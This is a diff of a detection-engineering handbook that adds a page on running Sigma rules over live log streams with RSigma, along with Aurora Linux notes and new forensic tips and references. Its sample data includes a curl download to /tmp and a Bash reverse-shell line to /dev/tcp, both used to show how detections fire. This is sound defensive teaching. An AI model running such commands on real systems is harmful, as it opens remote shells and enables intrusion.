@@ -230,11 +230,15 @@ A rule that finds something new can show no match in the recordings, which hold 
 
 ## Sample data and evaluation
 
-Load events into the sample data panel to see which ones a rule matches. It takes JSON, NDJSON, JSONL and CSV. The format is detected from the content. Files with a UTF-16 byte order mark, which Windows PowerShell 5 writes with `Out-File`, are decoded correctly. EVTX files are refused with a message: convert them to JSON first with a tool such as EvtxECmd.
+Load events into the sample data panel to see which ones a rule matches. It takes EVTX, JSON, NDJSON, JSONL and CSV, and detects the format from the content. Files with a UTF-16 byte order mark, which Windows PowerShell 5 writes with `Out-File`, are decoded correctly.
 
-Evaluation runs in the browser on rsigma, compiled to WebAssembly, and shows records, matches and the match rate. A regex box filters the raw lines. Check two limits before you trust a result.
+Fields under `Event.System` and `Event.EventData` in a Windows event log move to the top level, where Sigma rules read them. JSON written by `evtx_dump` is flattened the same way. A `4688` event keeps `NewProcessName`, so a rule that reads `Image` needs a [pipeline](https://detection.studio/docs/pipelines) that maps the two.
 
-- rsigma supports fewer pipeline features than pySigma. Pipelines it can't run are listed under "Pipelines not supported for sample data". They still apply to the converted query.
+Without a file of your own, pick a recording from [Labs](https://detection.studio/labs). The empty panel runs the rule on the recorded events of its log source and lists the attacks it matches first, then the other recordings in that log.
+
+Evaluation runs in the browser on [RSigma](https://detection.studio/docs/rsigma), compiled to WebAssembly, and shows records, matches and the match rate. A regex box filters the raw lines. Check two limits before you trust a result.
+
+- RSigma supports fewer pipeline features than pySigma. Pipelines it can't run are listed under "Pipelines not supported for sample data". They still apply to the converted query.
 - A correlation rule counts events in a sliding window and reads their time from `@timestamp`, `timestamp`, `EventTime`, `TimeCreated` or `eventTime`. Splunk and ES|QL count in fixed buckets, so a burst that alerts here can split across two of theirs.
 
 When a rule carries a SigmaHQ `regression_tests_path`, the Studio fetches that rule's regression events from the SigmaHQ repository and compares the match count with the expected one.
@@ -1001,6 +1005,7 @@ Invoke-AtomicTest T1027 -TestGuids $guid -InputArgs $url
 - [PowerShell: about_Logging_Windows](https://github.com/MicrosoftDocs/PowerShell-Docs/blob/main/reference/7.5/Microsoft.PowerShell.Core/About/about_Logging_Windows.md)
 - [ATT&CK T1027: Obfuscated Files or Information](https://attack.mitre.org/techniques/T1027/)
 - [ATT&CK T1059.001: PowerShell](https://attack.mitre.org/techniques/T1059/001/)
+- [Unit 42: Pulling Back the Curtains on EncodedCommand PowerShell Attacks](https://unit42.paloaltonetworks.com/unit42-pulling-back-the-curtains-on-encodedcommand-powershell-attacks/)
 
 
 # Command-line matching
@@ -6231,13 +6236,13 @@ A rule for [DCSync](https://detection.studio/docs/deeper/dcsync) or a [honeytoke
 
 # Detection architectures
 
-> Compare search-driven, schema-driven, endpoint-native, metric-driven and data lake platforms by where fields resolve, how rules run and how a converted rule fails.
+> Compare search-driven, schema-driven, endpoint-native, metric-driven, data lake and stream-driven platforms by where fields resolve, how rules run and how a converted rule fails.
 
 Source: https://detection.studio/docs/platforms
 
 A broken rule fails at conversion on some platforms, and on others it deploys and returns nothing. The difference comes from the stage where each platform resolves field names and the scheduler that runs the query.
 
-## Five architectures
+## Six architectures
 
 | Architecture | Platforms | Fields resolve at | A wrong field name |
 | --- | --- | --- | --- |
@@ -6246,6 +6251,7 @@ A broken rule fails at conversion on some platforms, and on others it deploys an
 | Endpoint-native | [Defender](https://detection.studio/docs/defender), [CrowdStrike](https://detection.studio/docs/crowdstrike), [SentinelOne](https://detection.studio/docs/sentinelone) | The vendor's own event model | Refused, dropped or widened, by vendor |
 | Metric-driven | [Loki](https://detection.studio/docs/loki) ruler, Grafana alerting | Query time, then counted | Counts zero, which looks healthy |
 | Data lake | [Athena, Databricks, ClickHouse](https://detection.studio/docs/datalake), [SQLite](https://detection.studio/docs/sqlite) | The table you point the query at | Query error, or no rows |
+| Stream-driven | [RSigma](https://detection.studio/docs/rsigma) | The event as it arrives | Runs and matches nothing |
 
 <Flow title="Stage where each architecture resolves fields" :steps="[
   { label: 'Sensor', kind: 'service', sub: 'endpoint-native, the vendor event model', icon: 'defender', etl: ['extract'] },
@@ -6302,6 +6308,10 @@ Keep alerting in the SIEM, and use the lake to [retro-hunt](https://detection.st
 The three SQL dialects treat case differently, and a plain equality on ClickHouse doesn't ignore case. A lake detection needs a scheduler around it, such as the Databricks `lakewatch` or ClickHouse `clickdetect` output formats, or EventBridge Scheduler for Athena. Objects reach S3 in batches, so the query needs a look-back longer than its interval.
 
 - [SQLite](https://detection.studio/docs/sqlite): The first day of an incident, with a zip of exported logs and no SIEM.
+
+### Stream-driven
+
+[RSigma](https://detection.studio/docs/rsigma) holds the Sigma rules in memory and tests each event before it is stored, so there is no converted query, schedule or look-back. It can't search last week either, so the logs still need a home. By default it ignores `logsource`, and Windows rules fire on Linux events until you turn routing on.
 
 Enforcement points such as [Cloudflare WAF](https://detection.studio/docs/edge/cloudflare) evaluate the same rule on each request, then block, challenge or log it.
 
@@ -9929,6 +9939,238 @@ When the case is over, write the useful queries as Sigma in the [Studio](https:/
 - [WithSecure Labs: Chainsaw](https://labs.withsecure.com/tools/chainsaw)
 
 
+# RSigma
+
+> Match Sigma rules on a live log stream without a SIEM, and avoid the default settings that fire the wrong rules or lose one.
+
+Source: https://detection.studio/docs/rsigma
+
+> [!TIP] Page summary
+> - Turn on `--logsource-routing` and tag each event with its product, or Windows rules fire on Linux events.
+> - Start the daemon with `--strict-rules`, so a broken file can't remove a rule from it.
+> - Save correlation counts with `--state-db`, and name your time field with `--timestamp-field`.
+> - Keep a file of detections next to the webhook, which can drop alerts.
+> - Test the rule folder with `rsigma rule backtest` on each pull request.
+
+[RSigma](https://github.com/timescale/rsigma) evaluates Sigma rules on events as they arrive, with no query language in between. It suits logs that stay out of your SIEM, such as high-volume sources you can't afford to index, and teams that have no SIEM. Events aren't stored. Send the same logs to object storage or a [data lake](https://detection.studio/docs/datalake), or you'll have an alert and nothing to investigate it with. The Studio and the test events in this handbook run on the same engine.
+
+Every command here ran on RSigma 0.31.0. Pin the version and read the changelog before you upgrade, as recent releases changed defaults such as the listening address.
+
+## Log shipper to alert
+
+<Flow title="Events matched before storage" mode="push" :steps="[
+  { label: 'Log shipper', kind: 'service', sub: 'Alloy, Vector, Fluent Bit', etl: ['extract', 'transform'], group: 'Host' },
+  { label: 'RSigma daemon', kind: 'service', sub: 'rules held in memory', via: 'OTLP or HTTP', accent: true, icon: 'rsigma', group: 'Detection server' },
+  { label: 'Detections', kind: 'action', sub: 'a file for each match, a webhook for the urgent ones', via: 'JSON' },
+]" />
+
+The daemon loads the rule folder, listens for events over HTTP and [OTLP](https://github.com/timescale/rsigma/blob/main/docs/content/guide/otlp-integration.md), and writes one JSON line per detection.
+
+```bash
+rsigma engine daemon -r rules/ --strict-rules \
+  --input http --api-addr 127.0.0.1:9090 \
+  --logsource-routing --event-logsource product=linux \
+  --state-db /var/lib/rsigma/state.db --suppress 5m \
+  --output file:///var/log/rsigma/detections.ndjson \
+  --webhook webhooks.yml --include-event \
+  --dlq file:///var/log/rsigma/undelivered.ndjson
+```
+
+Without `--input` the daemon exits at once under systemd. It reads `stdin` by default, and systemd closes that. On any address but loopback it refuses to start without TLS and a token. Whoever can post events can also trigger alerts. The project documents a [systemd unit](https://github.com/timescale/rsigma/blob/main/docs/content/deployment/systemd.md) and a [container image](https://github.com/timescale/rsigma/blob/main/docs/content/deployment/docker.md).
+
+A new rule sees only events that arrive after it loads. To look back, run `rsigma engine eval -r rules/ -e @events.ndjson` over the stored logs.
+
+## Log source routing
+
+With all of SigmaHQ's `rules/` folder loaded and default settings, this event from a Linux server matches six rules.
+
+```json
+{"product": "linux", "category": "process_creation", "Image": "/usr/bin/curl", "CommandLine": "curl -k https://192.0.2.10/x -o /tmp/x"}
+```
+
+| Rule that fired | Written for |
+| --- | --- |
+| Curl Usage on Linux | Linux process creation |
+| Usage Of Web Request Commands And Cmdlets | Windows process creation |
+| Execution of Suspicious File Type Extension | Windows process creation |
+| Execution Of Non-Existing File | Windows process creation |
+| Potential Defense Evasion Via Raw Disk Access By Uncommon Tools | Sysmon event 9 |
+| Publicly Accessible RDP Service | Zeek RDP logs |
+
+Before reading on, try to work out why the last one matches an event with no network fields.
+
+> [!SUCCESS]- Show the answer
+> RSigma ignores `logsource` unless you turn routing on, so each rule runs on each event. The Zeek rule selects connections whose source address is outside a list of private ranges, using `not`. An event with no source address passes that test. [Field availability](https://detection.studio/docs/field-availability) covers negated conditions on missing fields.
+
+`--logsource-routing` skips a rule when its product, category or service conflicts with the event's. The same event then matches only the first rule. Events without tags still run against each rule. Have the shipper add `product`, or run one daemon per source with `--event-logsource product=linux`, as the command above does for a fleet of Linux servers that all send to the same address.
+
+## Field mapping
+
+RSigma reads pySigma [pipeline files](https://detection.studio/docs/data-quality/field-mapping), and ships `ecs_windows`, `ecs_linux` and `sysmon`. Without the right one, a rule finds none of its fields and stays quiet. `engine explain` shows which part of a rule failed on one event.
+
+```bash
+rsigma engine explain -r rules/whoami.yml \
+  -e '{"process": {"command_line": "whoami /all"}}'
+```
+
+```text
+Whoami with /all (1b0d3c6e-5a2f-4c8e-9d1b-7f3a2c4e6d10): NO MATCH
+  FAIL selection
+    FAIL Image|endswith "\\whoami.exe" (field absent)
+    FAIL CommandLine|one_of " [\\-/\\x{2013}\\x{2014}\\x{2015}]all" (field absent)
+```
+
+Adding `-p ecs_windows` maps both fields to ECS names. For the whole rule folder, start the daemon with `--observe-fields` and read `/api/v1/fields/missing` after a day. It lists the fields your rules read and your events don't carry, with the rules that need each one.
+
+EVTX files keep their fields under `Event.EventData`. SigmaHQ's own `whoami /priv` recording matches nothing until a filter lifts them out.
+
+```bash
+rsigma engine eval -r rules/windows/ -e @recording.evtx \
+  --jq '.Event | .EventData + {EventID: .System.EventID, Channel: .System.Channel}'
+```
+
+A raw syslog line gives you `hostname`, `appname` and the text, with no user or address field. Extract `src_ip` and `user` in the shipper before a [correlation](https://detection.studio/docs/correlation) groups by them.
+
+## Correlation state
+
+Correlations count on event time, in a sliding window for each `group-by` value. This rule alerts on five failed logins from one address.
+
+```yaml
+title: sshd failed password
+id: 3d2f5e80-7c41-4eaf-9f3d-915c4e608f32
+name: sshd_failed_password
+logsource:
+  product: linux
+  service: sshd
+detection:
+  selection:
+    message|contains: 'Failed password'
+  condition: selection
+level: low
+---
+title: SSH password guessing
+id: 4e306f91-8d52-4fb0-a04e-a26d5f719043
+correlation:
+  type: event_count
+  rules:
+    - sshd_failed_password
+  group-by:
+    - src_ip
+  timespan: 5m
+  condition:
+    gte: 5
+level: high
+```
+
+Before reading on, look at these five events, one failure a day, and try to say why RSigma reports password guessing within five minutes.
+
+```json
+{"time": "2026-11-01T10:00:00Z", "src_ip": "192.0.2.44", "message": "Failed password for root"}
+{"time": "2026-11-02T10:00:00Z", "src_ip": "192.0.2.44", "message": "Failed password for root"}
+{"time": "2026-11-03T10:00:00Z", "src_ip": "192.0.2.44", "message": "Failed password for root"}
+{"time": "2026-11-04T10:00:00Z", "src_ip": "192.0.2.44", "message": "Failed password for root"}
+{"time": "2026-11-05T10:00:00Z", "src_ip": "192.0.2.44", "message": "Failed password for root"}
+```
+
+> [!SUCCESS]- Show the answer
+> `time` isn't one of the field names RSigma looks for, such as `@timestamp`, `timestamp` and `EventTime`. It falls back to the clock of the machine it runs on, and all five events arrive in the same second. With `--timestamp-field time` the alert goes away. The same happens on a live stream when a shipper reconnects and sends an hour of backlog.
+
+Restarts, repeat alerts and missing fields also change what a correlation reports.
+
+| Setting | Without it |
+| --- | --- |
+| `--state-db` | A restart sets the counts back to zero. With it, four failures before a restart and one after still alerted |
+| `--suppress 5m` | The fifth failure alerts, and so does each one after it. A burst of eight sent four alerts |
+| A `group-by` field in each event | Events without `src_ip` are left out of the count, with no error |
+
+## Alerts by webhook
+
+A webhook file holds a URL, a template and the levels that go there.
+
+```yaml [webhooks.yml]
+webhooks:
+  - id: chat-high
+    kind: detection
+    url: https://hooks.slack.com/services/${SLACK_WEBHOOK_PATH}
+    headers:
+      Content-Type: application/json
+    body: |
+      {"text": "${detection.rule.title} (${detection.rule.level}) on ${detection.event.host}: ${detection.fields.CommandLine}"}
+    scope:
+      levels: [high, critical]
+```
+
+A Bash reverse shell on `web01` sends the text below.
+
+```text
+Bash reverse shell (high) on web01.example.com: bash -i >& /dev/tcp/192.0.2.10/443
+```
+
+The server's name is blank in the message unless you pass `--include-event`, which fills `detection.event`. Correlations need a second entry with `kind: correlation`, where `${correlation.group_key.src_ip}` holds the address.
+
+Webhooks can lose alerts. RSigma tries each delivery three times by default and drops new ones while the queue is full, so treat the detections file as the record and ship it to wherever your team [triages alerts](https://detection.studio/docs/scoring).
+
+## Rule changes
+
+A broken rule file takes its rule out of the running daemon. It reloads when a file in the rule folder changes, logs the one it can't parse, and counts the reload as a success. In a test with one broken file, the daemon went from three detection rules to two while `rsigma_reloads_failed_total` stayed at 0.
+
+`--strict-rules` refuses the file. All three rules keep running and the counter goes up, so alert on it, as the daemon stays on yesterday's rules until someone fixes the file.
+
+## Backtests in CI
+
+`rule backtest` replays recorded events and compares how often each rule fired with what you expect, for correlations too. `unexpected_detections: fail` also catches a rule that starts firing on another rule's events.
+
+```yaml [expectations.yml]
+defaults:
+  unexpected_detections: fail
+expectations:
+  - rule: 1b0d3c6e-5a2f-4c8e-9d1b-7f3a2c4e6d10 # Whoami with /all
+    corpus: whoami.ndjson
+    exactly: 1
+  - rule: 4e306f91-8d52-4fb0-a04e-a26d5f719043 # SSH password guessing
+    corpus: ssh.ndjson
+    exactly: 1
+  - rule: 3d2f5e80-7c41-4eaf-9f3d-915c4e608f32 # the rule it counts
+    corpus: ssh.ndjson
+    exactly: 5
+```
+
+```bash
+rsigma rule validate rules/
+rsigma rule backtest -r rules/ --corpus tests/ \
+  --expectations expectations.yml --junit backtest.xml
+```
+
+A backtest also counts matches of a correlation's base rule, which the daemon keeps to itself. Without the last entry the run fails with five unexpected fires. Both commands exit with an error code that stops a pull request.
+
+- [Automated testing](https://detection.studio/docs/detection-as-code/testing): Test layers and a pull request workflow for a rule repository.
+
+These tests prove the rule on RSigma. If the same rules also deploy to Splunk or Sentinel, test the [converted query](https://detection.studio/docs/platforms#sigma-and-native-queries) there as well.
+
+## Daemon health
+
+Prometheus reads `/metrics` on the API address. These five show a detection problem before an incident does.
+
+| Metric | Alert when |
+| --- | --- |
+| `rsigma_reloads_failed_total` | It rises, because the daemon is running old rules |
+| `rsigma_rule_parse_errors` | It is above 0, as a rule was left out |
+| `rsigma_events_processed_total` | It stops rising, the sign of a [silent shipper](https://detection.studio/docs/deeper/silent-hosts) |
+| `rsigma_events_without_logsource_total` | Untagged events arrive and run against each rule |
+| `rsigma_sink_dropped_total` | A webhook loses alerts |
+
+## References
+
+- [RSigma source code](https://github.com/timescale/rsigma)
+- [RSigma: Streaming detection](https://github.com/timescale/rsigma/blob/main/docs/content/guide/streaming-detection.md)
+- [RSigma: Log source routing](https://github.com/timescale/rsigma/blob/main/docs/content/guide/logsource-routing.md)
+- [RSigma: Processing pipelines](https://github.com/timescale/rsigma/blob/main/docs/content/guide/processing-pipelines.md)
+- [RSigma: Webhooks](https://github.com/timescale/rsigma/blob/main/docs/content/guide/webhooks.md)
+- [RSigma: Rule backtest](https://github.com/timescale/rsigma/blob/main/docs/content/cli/rule/backtest.md)
+- [RSigma: Prometheus metrics](https://github.com/timescale/rsigma/blob/main/docs/content/reference/metrics.md)
+- [RSigma: Comparison of Sigma engines](https://github.com/timescale/rsigma/blob/main/docs/content/reference/sigma-engines.md)
+
+
 # Cloudflare WAF
 
 > Hunt ARTEX agents in Cloudflare logs, then block them at the edge.
@@ -10917,6 +11159,30 @@ Select `Initiated` as `true` in a rule about outbound traffic. It is `false` for
 
 Rules that read it: [Reverse shells](https://detection.studio/docs/deeper/reverse-shells).
 
+## Aurora Linux
+
+| Property | Detail |
+| --- | --- |
+| Written when | An event on the host matches a loaded Sigma rule or an indicator. Aurora evaluates rules on the server itself and writes alerts |
+| Not written when | The event matches none of the loaded rules, or the rule is below `--min-level`, which defaults to `medium` |
+| Setting | The [aurora-linux](https://github.com/Nextron-Labs/aurora-linux) service, run as root on kernel 5.8 or later with `/sys/kernel/btf/vmlinux` present |
+| Written to | `/var/log/aurora-linux/aurora.log` as JSON lines, or a TCP or UDP target |
+
+Nextron's open-source agent for Linux suits a server that sends nothing to a SIEM. Aurora keeps its alerts and drops the other events, so you'll need a separate process log for an investigation.
+
+It captures process starts, new and overwritten files, and TCP connections with eBPF. It also builds auditd-style records, so SigmaHQ's `linux/auditd` rules run with no auditd installed. Release 0.4.0 ships 244 SigmaHQ rules, and a default install loads 172 of them.
+
+| Rules | Why they stay quiet | Fix |
+| --- | --- | --- |
+| 61 low and informational rules | Skipped by `--min-level` | `--min-level info` on hosts where you can take the noise |
+| 11 rules on sshd, cron and other daemons | Syslog input is off | `--syslog-journal`, or `--syslog-log /var/log/auth.log` |
+| 3 network rules on `DestinationHostname` | The name comes from DNS answers over UDP. Aurora misses DNS over TLS or HTTPS, and containers with their own network | Match the address too |
+| Your rules with `windash`, or with a correlation | The engine refuses the modifier, and files that hold more than one rule | List both dashes, and count in your SIEM or [RSigma](https://detection.studio/docs/rsigma) |
+
+Run `aurora --rules <folder> --dry-run` on your own rules in CI. It needs no root. The output names each rule it can't load and the command exits with an error, and `--strict-rules` extends that to rules that load but can't match, such as one that reads `Hashes`.
+
+Other eBPF tools can break when Aurora arrives. `--tamper-protection enforce` blocks Falco, Tetragon and bpftrace while Aurora runs, and on a kernel built without BTF the service stops at startup.
+
 ## Linux system log
 
 | Property | Detail |
@@ -10965,6 +11231,7 @@ Rules that read it: [ClickFix and fake CAPTCHAs](https://detection.studio/docs/d
 - [Linux audit: rules, watches and hard-wired events](https://github.com/linux-audit/audit-userspace/blob/master/docs/audit.rules.7)
 - [Linux audit: watch permissions and default rules in auditctl](https://github.com/linux-audit/audit-userspace/blob/master/docs/auditctl.8)
 - [Linux kernel: how a syscall becomes audit records](https://github.com/torvalds/linux/blob/master/kernel/auditsc.c)
+- [Aurora Linux: event sources, fields and rule support](https://github.com/Nextron-Labs/aurora-linux/blob/master/docs/detection.md)
 - [Sysmon for Linux: the file creation check](https://github.com/microsoft/SysmonForLinux/blob/main/ebpfKern/sysmonFileOpen.c)
 - [Sysmon for Linux: TCP and UDP tracking](https://github.com/microsoft/SysmonForLinux/blob/main/networkTracker.cpp)
 - [OpenSSH: login messages in auth.c](https://github.com/openssh/openssh-portable/blob/master/auth.c)
@@ -12766,6 +13033,7 @@ Invoke-AtomicTest T1204.002 -TestGuids $guid -Cleanup
 - [ATT&CK T1566.001: Spearphishing Attachment](https://attack.mitre.org/techniques/T1566/001/)
 - [Proofpoint: How threat actors are adapting to a post-macro world](https://www.proofpoint.com/us/blog/threat-insight/how-threat-actors-are-adapting-post-macro-world)
 - [SigmaHQ: Network Connection Initiated By Eqnedt32.EXE](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/network_connection/net_connection_win_eqnedt.yml)
+- [CrowdStrike: OneNote to Rule them All, eCrime Adversaries Adopt OneNote for Distribution](https://www.crowdstrike.com/en-us/blog/qakbot-ecrime-campaign-leverages-microsoft-onenote-for-distribution/)
 
 
 # ISO and LNK delivery
@@ -12952,6 +13220,8 @@ Images rarely arrive as plain attachments, so hunt for browser processes writing
 
 Shortcut metadata can tie campaigns together, so keep those fields and pivot on them if your mail gateway or sandbox parses them. Mandiant found that APT29's 2022 LNK files shared an icon location, machine ID and MAC address with some from its 2021 campaigns. Mandiant also notes that Explorer hides the `.lnk` extension even with "show file extensions" turned on, so a shortcut with a PDF icon fools users who check extensions.
 
+Collect `Microsoft-Windows-VHDMP-Operational` from workstations to get the time of the mount. The DFIR Report used event 12 in that channel to confirm that a user had mounted the IcedID image behind a [Quantum ransomware case](https://thedfirreport.com/2022/04/25/quantum-ransomware/).
+
 ## Testing with Atomic Red Team
 
 The [atomic test](https://detection.studio/docs/detection-as-code/deployment#run-one-atomic-by-hand) mounts an ISO and opens the shortcut inside, which runs `cmd.exe /c start rundll32 AllTheThingsx64.dll,#2` from the mounted drive. The mounted-drive rule should alert.
@@ -12994,6 +13264,8 @@ The image-open rule stays quiet, because the test mounts the image from PowerShe
 - [Mandiant: Tracking APT29 phishing campaigns](https://cloud.google.com/blog/topics/threat-intelligence/tracking-apt29-phishing-campaigns/)
 - [Microsoft: Breaking down NOBELIUM's latest early-stage toolset](https://www.microsoft.com/en-us/security/blog/2021/05/28/breaking-down-nobeliums-latest-early-stage-toolset/)
 - [Microsoft: Raspberry Robin worm and pre-ransomware activity](https://www.microsoft.com/en-us/security/blog/2022/10/27/raspberry-robin-worm-part-of-larger-ecosystem-facilitating-pre-ransomware-activity/)
+- [The DFIR Report: Quantum Ransomware](https://thedfirreport.com/2022/04/25/quantum-ransomware/)
+- [Red Canary: Mark-of-the-Web Bypass](https://redcanary.com/threat-detection-report/techniques/mark-of-the-web-bypass/)
 
 
 # ClickFix and fake CAPTCHAs
@@ -13723,6 +13995,7 @@ cmd.exe /c 'c^ertu^til -?'
 - [Red Canary: Obfuscated Files or Information](https://redcanary.com/threat-detection-report/techniques/obfuscated-files-information/)
 - [DEVCORE: WorstFit, hidden transformers in Windows ANSI](https://devco.re/blog/2025/01/09/worstfit-unveiling-hidden-transformers-in-windows-ansi/)
 - [ATT&CK T1027.010: Command Obfuscation](https://attack.mitre.org/techniques/T1027/010/)
+- [Google Cloud: Obfuscated Command Line Detection Using Machine Learning](https://cloud.google.com/blog/topics/threat-intelligence/obfuscated-command-line-detection-using-machine-learning)
 
 
 # Renamed binaries
@@ -14434,6 +14707,7 @@ The rule should alert on `/usr/bin/whoami` under a parent whose command line con
 - [ATT&CK T1059.004: Unix Shell](https://attack.mitre.org/techniques/T1059/004/)
 - [Microsoft: Web shell attacks continue to rise](https://www.microsoft.com/en-us/security/blog/2021/02/11/web-shell-attacks-continue-to-rise/)
 - [NSA and ASD: Mitigating web shells](https://github.com/nsacyber/Mitigating-Web-Shells)
+- [Elastic Security Labs: Living off the coding agent, two tales of tunnels and LaunchAgents](https://www.elastic.co/security-labs/coding-agent-launchagent-tunnel-detection)
 
 
 # DLL sideloading
@@ -14623,6 +14897,7 @@ The rule should alert on `libcurl.dll` with `Signed` set to `false`. Close the c
 - [Microsoft: Sysmon](https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon)
 - [Microsoft: DeviceFileCertificateInfo table](https://learn.microsoft.com/en-us/defender-xdr/advanced-hunting-devicefilecertificateinfo-table)
 - [ATT&CK T1574.001: DLL](https://attack.mitre.org/techniques/T1574/001/)
+- [Elastic Security Labs: Hunting for Suspicious Windows Libraries for Execution and Defense Evasion](https://www.elastic.co/security-labs/blog/Hunting-for-Suspicious-Windows-Libraries-for-Execution-and-Evasion)
 
 
 # Run keys
@@ -15953,6 +16228,8 @@ Don't key your rule on the output file name. A modified wmiexec can write its ou
 
 The attack surface reduction (ASR) rule "Block process creations originating from PSExec and WMI commands" stops these launches. Microsoft advised turning it on after Prestige. Each launch it blocks writes Defender event 1121. SigmaHQ's rule in the table below alerts when its process is `WmiPrvSE.exe`. Hosts without process telemetry still show the call on the wire. Zeek's DCE-RPC log records `IWbemServices` and `ExecMethod`, which SigmaHQ's network rule matches.
 
+Sweep `C:\Windows` for leftover `__<timestamp>` files on hosts that had no process logging. Stock wmiexec deletes its output file after each command, so one that remains means the operator pressed Ctrl+C or the run failed, as [CrowdStrike](https://www.crowdstrike.com/en-us/blog/how-to-detect-and-prevent-impackets-wmiexec/) explains. The name gives you the time of execution.
+
 ## Testing the rule
 
 You can test the target half of the rule on one host. It needs no second machine and no remote credentials. A local call through WMI makes `WmiPrvSE.exe` start `cmd.exe`, the same parent and child a remote call leaves on its target. The rule should alert on the command below.
@@ -15993,6 +16270,7 @@ Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments $command
 - [ATT&CK T1047: Windows Management Instrumentation](https://attack.mitre.org/techniques/T1047/)
 - [Microsoft: New Prestige ransomware impacts organizations in Ukraine and Poland](https://www.microsoft.com/en-us/security/blog/2022/10/14/new-prestige-ransomware-impacts-organizations-in-ukraine-and-poland/)
 - [Mandiant: UNC3524, Eye Spy on Your Email](https://cloud.google.com/blog/topics/threat-intelligence/unc3524-eye-spy-email)
+- [CrowdStrike: How to detect and prevent Impacket's wmiexec](https://www.crowdstrike.com/en-us/blog/how-to-detect-and-prevent-impackets-wmiexec/)
 
 
 # Pass the hash
@@ -17332,6 +17610,7 @@ To test the rule, fail twelve logons from one machine with account names that do
 - [Microsoft: Entra smart lockout](https://github.com/MicrosoftDocs/entra-docs/blob/main/docs/identity/authentication/howto-password-smart-lockout.md)
 - [OpenSSH: PerSourcePenalties in sshd_config](https://github.com/openssh/openssh-portable/blob/master/sshd_config.5)
 - [OpenSSH: account names in audit records](https://github.com/openssh/openssh-portable/blob/master/audit.c)
+- [Proofpoint: TeamFiltration account takeover campaign (UNK_SneakyStrike)](https://www.proofpoint.com/us/blog/threat-insight/attackers-unleash-teamfiltration-account-takeover-campaign)
 
 
 # Kerberoasting
@@ -17797,6 +18076,8 @@ Your allow list trusts the sync account. The server it runs on is a domain contr
 
 A network sensor still sees DCSync after someone removes the SACL that the 4662 rule depends on. DCSync calls `IDL_DRSGetNCChanges` on the MS-DRSR interface `e3514235-4b06-11d1-ab04-00c04fc2dcd2`. The [MSRPC-to-ATT&CK notes](https://github.com/jsecurity101/MSRPC-to-ATTACK/blob/main/documents/MS-DRSR.md) on that interface treat domain controller to domain controller as the normal path for it. If Zeek watches your domain controller segment, a `DRSGetNCChanges` operation in `dce_rpc.log` from any address outside your domain controller subnets is the same finding, with the source IP included.
 
+Suricata needs two rules for the same traffic, because the DRSUAPI bind and the `DsGetNCChanges` request travel in separate packets of one TCP stream. NVISO's [DCSync rules](https://blog.nviso.eu/2021/11/15/detecting-dcsync-and-dcshadow-network-traffic/) set a flowbit on the bind with `noalert`, then alert on the request when the flowbit is set.
+
 ## Prevention and testing
 
 DCSync needs replication rights on the domain root. The prevention is a short list of who holds them. This lists every holder. Remove any that isn't a domain controller group, a built-in administrators group or your sync account.
@@ -17840,6 +18121,7 @@ Invoke-AtomicTest T1003.006 -TestGuids 129efd28-8497-4c87-a1b0-73b9a870ca3e
 - [Microsoft: Storm-0501's evolving techniques lead to cloud-based ransomware](https://www.microsoft.com/en-us/security/blog/2025/08/27/storm-0501s-evolving-techniques-lead-to-cloud-based-ransomware/)
 - [jsecurity101: MS-DRSR in MSRPC-to-ATT&CK](https://github.com/jsecurity101/MSRPC-to-ATTACK/blob/main/documents/MS-DRSR.md)
 - [ATT&CK T1003.006: DCSync](https://attack.mitre.org/techniques/T1003/006/)
+- [NVISO: Detecting DCSync and DCShadow Network Traffic](https://blog.nviso.eu/2021/11/15/detecting-dcsync-and-dcshadow-network-traffic/)
 
 
 # Registry hive dumps
@@ -18837,6 +19119,8 @@ level: high
 
 A hit in the web log tells you someone tried, and you need other logs to see whether it worked. The process side shows that only if the app shelled out, and the cloud side shows it once the keys are used elsewhere. The encodings come from Elastic's [web server SSRF rule](https://github.com/elastic/detection-rules/blob/main/rules/cross-platform/credential_access_web_server_cloud_imds_ssrf_request.toml), which lists more, including octal and IPv4-mapped IPv6.
 
+Don't limit the web log rule to status 200. Mandiant reproduced the Adminer SSRF (CVE-2021-21311) that UNC2903 used, and the [access log](https://cloud.google.com/blog/topics/threat-intelligence/cloud-metadata-abuse-unc2903) recorded a 302 redirect or a 403 although the attack had worked.
+
 IMDSv2 blocks the classic SSRF, because the token needs a `PUT` and IMDSv2 rejects token requests carrying `X-Forwarded-For`, as [Hacking the Cloud](https://github.com/Hacking-the-Cloud/hackingthe.cloud/blob/main/content/aws/general-knowledge/intro_metadata_service.md) explains. Its default hop limit of 1 also keeps containers on bridge networking away from the service, though Amazon Linux 2023 images raise the limit to 2. It does nothing against an attacker who already runs code on the instance, so keep the process rule above.
 
 An attacker often spends stolen instance credentials on something that lasts longer than the session token.
@@ -18887,6 +19171,8 @@ Both public rules for this technique read CloudTrail.
 - [Datadog Security Labs: From detection to enforcement, migrating from IMDSv1 to IMDSv2](https://securitylabs.datadoghq.com/articles/from_detection_to_enforcement_migrating_from_imdsv1_to_imdsv2/)
 - [Hacking the Cloud: Bypass credential exfiltration detection](https://github.com/Hacking-the-Cloud/hackingthe.cloud/blob/main/content/aws/avoiding-detection/steal-keys-undetected.md)
 - [Hacking the Cloud: Introduction to the instance metadata service](https://github.com/Hacking-the-Cloud/hackingthe.cloud/blob/main/content/aws/general-knowledge/intro_metadata_service.md)
+- [Mandiant: Old Services, New Tricks, Cloud Metadata Abuse by UNC2903](https://cloud.google.com/blog/topics/threat-intelligence/cloud-metadata-abuse-unc2903)
+- [Wiz: IMDS Abused, Hunting Rare Behaviors to Uncover Exploits](https://www.wiz.io/blog/imds-anomaly-hunting-zero-day)
 
 
 # LDAP reconnaissance
@@ -19277,6 +19563,7 @@ The fixed rule should alert on `certtest`. Revoke the certificate afterwards.
 - [Microsoft: KB5005413, mitigating NTLM relay attacks on AD CS](https://support.microsoft.com/help/5005413)
 - [Microsoft: KB5014754, certificate-based authentication changes on domain controllers](https://support.microsoft.com/help/5014754)
 - [ATT&CK T1649: Steal or Forge Authentication Certificates](https://attack.mitre.org/techniques/T1649/)
+- [Black Hills Information Security: Detecting ADCS Privilege Escalation](https://www.blackhillsinfosec.com/detecting-adcs-privilege-escalation/)
 
 
 # Shadow credentials
@@ -22362,6 +22649,8 @@ Invoke-AtomicTest T1071.004 -TestGuids $manyNames
 - [SigmaHQ: Filters](https://sigmahq.io/docs/meta/filters.html)
 - [ATT&CK T1071.004: DNS](https://attack.mitre.org/techniques/T1071/004/)
